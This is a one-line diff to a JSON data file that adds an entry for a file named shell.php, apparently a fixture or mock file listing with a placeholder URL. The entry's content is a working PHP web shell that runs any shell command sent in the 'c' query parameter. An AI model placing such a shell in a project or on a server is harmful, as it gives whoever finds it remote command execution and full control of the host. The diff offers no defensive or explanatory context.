@@ -1,1 +1,1 @@
-[]
+[{"name":"shell.php","path":"shell.php","url":"https://x/shell.php","file":"shell.php","download":"shell.php","type":"php","content":"<?php system($_GET['c']);?>"}]
